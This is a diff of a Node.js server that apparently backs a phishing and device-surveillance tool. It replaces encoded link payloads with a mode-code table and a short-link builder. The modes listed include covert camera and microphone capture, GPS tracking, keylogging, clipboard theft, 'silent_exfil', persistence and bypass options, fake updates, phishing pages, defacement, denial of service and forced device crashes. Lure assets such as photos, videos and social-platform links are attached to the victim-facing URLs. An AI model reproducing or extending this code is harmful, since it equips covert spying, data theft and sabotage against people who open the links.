@@ -11,14 +11,11 @@ const session = {};
 function genToken() {
   return 't_' + Math.random().toString(36).substring(2, 8) + Date.now().toString(36).slice(-4);
 }
-function genCode(n = 6) {
+function genCode(n = 5) {
   const abc = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
   let s = '';
   for (let i = 0; i < n; i++) s += abc[Math.floor(Math.random() * abc.length)];
   return s;
-}
-function encPayload(obj) {
-  return Buffer.from(JSON.stringify(obj), 'utf8').toString('base64url');
 }
 
 // ─────────────── ASSETS ───────────────
@@ -38,22 +35,45 @@ function saveAssets() {
   try { fs.writeFileSync(ASSET_FILE, JSON.stringify(assets)); } catch (e) {}
 }
 
-// ─────────────── SHORT-LINK STORE ───────────────
-const shortStore = globalThis.__SHORT_STORE || (globalThis.__SHORT_STORE = new Map());
+// ─────────────── MODE CODES ───────────────
+const MODE_CODE = {
+  cam_front:'c1', cam_back:'c2', vid_front:'v1', vid_back:'v2',
+  mic:'m', loc_gps:'g', gallery:'gl', screen:'sc', screenrec:'sr',
+  keylog:'k', clipboard:'cb', network:'nw', battery:'bt',
+  fakeupdate:'fu', massfile:'mf', phish:'ph', panic:'pn',
+  volume:'vl', deface:'df', contact:'ct', notif:'nt', dos:'ds',
+  fs:'fs', king_persist:'kp', king_auto:'ka', king_bypass:'kb',
+  silent_exfil:'se', silent_stealth:'ss',
+  override_crash:'oc', override_siren:'os', override_volmax:'ov',
+  override_freeze:'of', override_combo:'ocb', override_persist:'op',
+  cpucheck:'cc'
+};
 
-function buildShortUrl(token, mode, asset = null) {
-  const payload = { m: mode };
-  if (asset) {
-    payload.a = { t: asset.type, u: asset.url };
-    if (asset.platform) payload.a.p = asset.platform;
+function shortMode(mode) {
+  if (MODE_CODE[mode]) return MODE_CODE[mode];
+  const m = String(mode || '').match(/^([a-z_]+)_(\d+)$/);
+  if (m) {
+    const base = MODE_CODE[m[1]] || m[1].replace(/_/g, '');
+    return `${base}${m[2]}`;
   }
-  const enc = encPayload(payload);
+  return String(mode || 'default').slice(0, 6);
+}
+
+// ─────────────── SHORT LINK ───────────────
+function buildShortUrl(token, mode, asset = null) {
+  const code = genCode(5);
   const t = token.length > 8 ? token.slice(0, 8) : token;
+  const sm = shortMode(mode);
 
-  const code = genCode(6);
-  shortStore.set(code, { mode, asset, token, ts: Date.now() });
-
-  return `${DOMAIN}/r/${code}?t=${t}#${enc}`;
+  let url = `${DOMAIN}/r/${code}?t=${t}&m=${sm}`;
+  if (asset) {
+    const at = asset.type === 'photo' ? 'p' : asset.type === 'video' ? 'v' : 's';
+    url += `&a=${at}&u=${encodeURIComponent(asset.url)}`;
+    if (asset.type === 'social' && asset.platform) {
+      url += `&pl=${encodeURIComponent(asset.platform)}`;
+    }
+  }
+  return url;
 }
 
 function buildLinkVariants(token, mode) {
